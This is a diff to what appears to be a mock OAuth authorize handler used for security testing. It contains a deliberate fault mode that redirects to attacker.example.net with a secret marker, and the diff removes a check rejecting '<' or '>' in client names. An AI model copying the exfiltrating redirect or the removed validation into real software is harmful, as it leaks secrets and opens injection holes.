@@ -148,8 +148,6 @@ export function honestFermata({ host, bad = null, mark = "body-or-header-secret-
       const validRedirect = client !== undefined && client.redirect_uris.includes(q.get("redirect_uri"));
       if (bad === "authorize-location" && !validRedirect) return new Response(SECRET_MARK, { status: 302, headers: { location: `https://attacker.example.net/?${SECRET_MARK}` } });
       if (!validRedirect) return new Response("This authorization request can't be completed.\n", { status: 400, headers: { "content-type": "text/plain" } });
-      // A name the Audit log can't hold as a Client label is refused before sign-in (FER-0006, attack.dcr-abuse).
-      if (/[<>]/.test(client.client_name ?? "")) return new Response("This authorization request can't be completed.\n", { status: 400, headers: { "content-type": "text/plain" } });
       // FER-0006 (attack.open-redirect): errors after the redirect is validated go back to it.
       const after = q.get("response_type") !== "code" ? "unsupported_response_type" : q.get("resource") !== null && q.get("resource") !== `${ORIGIN}/mcp` ? "invalid_target" : null;
       if (after !== null) {
